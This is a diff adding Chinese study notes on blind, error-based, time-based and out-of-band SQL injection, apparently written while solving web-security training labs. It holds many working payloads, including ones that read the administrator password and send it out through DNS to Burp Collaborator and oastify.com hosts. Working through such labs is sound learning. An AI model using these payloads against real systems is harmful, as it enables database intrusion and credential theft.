@@ -445,3 +445,210 @@ AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1
 ![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_2.png)
 
 然后按照顺序拼出密码就好了。
+
+
+## SQL 注入盲注笔记
+
+### 布尔盲注：CASE WHEN 条件报错
+
+我们在测试是否存在布尔盲注时，除了用 `' and 1=1 --` 和 `' and 1=2 --` 成对对照，也还能用：
+
+```sql
+' and (select case when (1=1) then 1/0 else 'a' end)='a'
+```
+
+这个 payload 的原理是：当我们可控的条件为真时，它会计算 `1/0`；0 不能作除数，在 SQL Server / PostgreSQL / Oracle 上必然报错（MySQL 返回 NULL，不报错），把真假差异放大成报错页。在页面差异太弱、看不出来时，它更容易判断条件的真假。
+
+该 payload 对应的查列 payload 为：
+
+```sql
+' and (select case when (Username = 'Administrator' and substring(Password, 1, 1) > 'm') then 1/0 else 'a' end from Users)='a
+```
+
+### 例 10：带条件错误的盲 SQL 注入
+
+该题还是给了我们表名、列名，让我们查找 administrator 的密码。我们先测试是否存在布尔盲注：
+
+1. 先用 `'` 测试了存在 SQL 注入。
+2. 然后用两个 `'`（也就是 `''`）将语法闭合，让它不报错；其实也可以用 `--` 注释，效果一样。
+3. 然后用 `'||null||'` 连接符塞一个 null，测试可用。
+4. 然后用 `'||(select '')||'`，发现报错了，猜测可能不是 MySQL 数据库。
+5. 然后用 `'||(select '' from dual)||'`，发现没报错，说明是 Oracle 数据库。
+6. 然后测试题目给的表是否可用：`'||(select '' from users where rownum = 1)||'`（rownum 是 Oracle 数据库的默认列），没报错说明这个表是存在的。
+7. 然后测试列是否存在：`'||(select case when (1=1) then to_char(1/0) else '' end from users where username='administrator')||'`。
+
+然后查询语句基本就成形了，接下来查询密码的长度：
+
+```sql
+'||(select case when length(password)=20 then to_char(1/0) else '' end from users where username='administrator')||'
+```
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_1.png)
+
+然后稍微变形一下，查找密码的第一个字符是什么：
+
+```sql
+'||(select case when substr(password,1,1)='a' then to_char(1/0) else '' end from users where username='administrator')||'
+```
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_2.png)
+
+然后进一步爆破：
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_3.png)
+
+然后把结果按照顺序拼起来，就获得密码了。
+
+---
+
+## 报错注入
+
+数据库配置错误有时会导致应用返回详细的错误信息，而这些信息可能对攻击者有用。比如，向参数 id 注入一个单引号后，页面出现如下错误：
+
+```
+Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''. Expected char
+```
+
+这条错误显示了应用用我们的输入拼接出的完整 SQL 查询，也说明注入点位于单引号字符串内部。这样一来，构造有效的恶意负载会更容易；同时，把语句剩余部分注释掉，可以防止多余的引号破坏语法。
+
+有时，你还可以促使应用生成包含查询返回数据的错误信息。这实际上把原本只能盲注的漏洞变成了“可见”的漏洞。可以用 `CAST()` 函数做到这一点，它允许把一种数据类型转换为另一种。例如，假设查询中包含以下语句：
+
+```sql
+CAST((SELECT example_column FROM example_table) AS int)
+```
+
+通常，你试图读取的数据是字符串；尝试把它转换成不兼容的类型（例如 `int`）可能产生类似下面的错误：
+
+```
+ERROR: invalid input syntax for type integer: "Example data"
+```
+
+当字符数限制导致无法触发条件响应时，这种查询也可能非常有用。
+
+### 例 11：可视化基于错误的 SQL 注入
+
+这题也是给了我们表名和列名，让我们查找 administrator 的密码，不过用的是报错注入的方法。
+
+先用 `'` 测试，确认存在 SQL 注入，且报错页面回显了详细的 SQL 错误信息，从报错信息中可以看出来用的是 PostgreSQL 数据库。
+
+然后用 `' and 1=cast(abc as int) --`，可以看到回显了 abc。
+
+那么用 `' and 1=cast((select username from users limit 1) as int) --` 可以查出第一个用户名（用 `limit 1` 是因为无法同时显示所有内容；去掉 cookie 值是因为长度超出上限了）。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_4.png)
+
+把 username 换成 password，就获得 Administrator 用户的密码了。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_5.png)
+
+---
+
+## 时间盲注
+
+如果应用程序在执行 SQL 查询时遇到数据库错误并能妥善处理，响应就不会有任何差别。在这种情况下，前面那种诱导条件错误的技术就不起作用。
+
+此时通常可以依据注入条件为真还是为假来触发时间延迟，从而利用盲 SQL 注入漏洞。因为 SQL 查询通常由应用程序同步执行，延迟查询的执行也会延迟 HTTP 响应，所以可以通过接收 HTTP 响应所需的时间来判断注入条件的真假。
+
+触发时间延迟的方法取决于数据库类型。例如，在 Microsoft SQL Server 上，可以这样测试条件，并在条件为真时触发延迟：
+
+```sql
+'; IF (1=2) WAITFOR DELAY '0:0:10'--
+'; IF (1=1) WAITFOR DELAY '0:0:10'--
+```
+
+第一条输入不会触发延迟，因为条件 `1=2` 为假；第二条会触发 10 秒延迟，因为 `1=1` 为真。
+
+利用这种技术，可以每次只测试一个字符，逐个字符地检索数据：
+
+```sql
+'; IF (SELECT COUNT(Username) FROM Users WHERE Username = 'Administrator' AND SUBSTRING(Password, 1, 1) > 'm') = 1 WAITFOR DELAY '0:0:{delay}'--
+```
+
+### 例 12：带有时间延迟和信息检索功能的盲 SQL 注入
+
+这题也是给了我们表名和列名，让我们查找 administrator 的密码。
+
+用 `'||pg_sleep(3)--` 测试出存在时间盲注，且后端用的是 PostgreSQL 数据库。
+
+然后用 `' %3Bselect case when (1=1) then pg_sleep(3) else pg_sleep(0) end --` 找到查询 payload 的雏形（`%3B` 是 `;`，这里用了 SQL 的堆叠注入）。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_6.png)
+
+然后用 `'%3Bselect case when(username='administrator' AND LENGTH(password)>19) then pg_sleep(3) else pg_sleep(0) end from users --` 测试出密码的长度。
+
+最后用 `'%3Bselect case when(username='administrator' AND substr(password,1,1)='a') then pg_sleep(3) else pg_sleep(0) end from users --` 跑脚本，最后做出来。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_7.png)
+
+然后进一步爆破，然后将密码拼起来就好。
+
+
+
+---
+
+## 利用带外（OAST）技术进行盲 SQL 注入
+
+应用程序可能像前面的例子那样执行同一条 SQL 查询，但改为异步：它在原线程中继续处理用户请求，另开一个线程带着 tracking cookie 去执行查询。此时查询仍存在 SQL 注入漏洞，但前面讲过的技术都失效了——响应既不取决于查询是否返回数据，也不取决于是否报错或耗时多久。
+
+这时，通常可以通过让我们控制的系统产生带外网络交互，来利用盲 SQL 注入。交互可以由注入条件的真假触发，因此能一次推断一部分信息；更直接的做法是，让数据随网络交互外带出来。
+
+可用的网络协议有多种，但最有效的是 DNS。因为生产系统运行离不开 DNS 查询，很多生产网络允许 DNS 查询自由出站。
+
+最简单、最可靠的带外工具是 Burp Collaborator。它是一台服务器，自己实现了多种网络服务（包括 DNS），能检测你是否收到交互。发送单个 payload 后，只要发生任何网络交互，它都能发现并记录。Burp Suite Professional 已内置客户端，开箱即用；详见 Burp Collaborator 文档。
+
+触发 DNS 查询的写法取决于数据库类型。例如，在 Microsoft SQL Server 上可以用：
+
+```sql
+'; exec master..xp_dirtree '//0efdymgw1o5w9inae8mg4dfrgim9ay.burpcollaborator.net/a'--
+```
+
+这会让数据库去解析下面这个域名：
+
+```
+0efdymgw1o5w9inae8mg4dfrgim9ay.burpcollaborator.net
+```
+
+在 Burp Collaborator 里生成一个唯一子域，再轮询 Collaborator 服务器，就能确认何时收到了 DNS 查询。
+
+### 例 13：带外交互的盲 SQL 注入
+
+该题已经默认跑的是 Oracle 数据库了，所以用：
+
+```sql
+'+union+select+extractvalue(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//BURP-COLLABORATOR-SUBDOMAIN/">+%25remote%3b]>'),'/l')+FROM+dual--
+```
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_8.png)
+
+这个 payload 利用了 XXE（外部实体注入），然后解析了这个 url，所以 Burp Collaborator 能收到 DNS 查询。但好像因为我用的是校园网，可能有神秘力量，导致我没收到任何的结果。
+
+确认了触发带外交互的方法后，你可以使用带外通道从易受攻击的应用程序中提取数据。例如：
+
+```sql
+'; declare @p varchar(1024);set @p=(SELECT password FROM users WHERE username='Administrator');exec('master..xp_dirtree "//'+@p+'.cwcsgt05ikji0n1f2qlzn5118sek29.burpcollaborator.net/a"')--
+```
+
+此输入读取 Administrator 用户密码，附加唯一的协作者子域，并触发 DNS 查询。此查询允许你查看捕获的密码：
+
+```
+S3cure.cwcsgt05ikji0n1f2qlzn5118sek29.burpcollaborator.net
+```
+
+带外（OAST）技术是检测和利用盲目 SQL 注入的强大手段，因为成功概率高且能够直接在带外通道内窃取数据。因此，即使在其他盲利用技术有效的情况下，OAST 技术通常更为可取。
+
+```sql
+'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.7jra5bn02cqh39rpm4j0oalp5gb8zzno.oastify.com/">+%25remote%3b]>'),'/l')+FROM+dual--
+```
+
+### 例 14：盲 SQL 注入与带外数据外泄
+
+```sql
+'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.BURP-COLLABORATOR-SUBDOMAIN/">+%25remote%3b]>'),'/l')+FROM+dual--
+```
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_9.png)
+
+在 Burp Collaborator 面板中获得密码：
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_10.png)
+
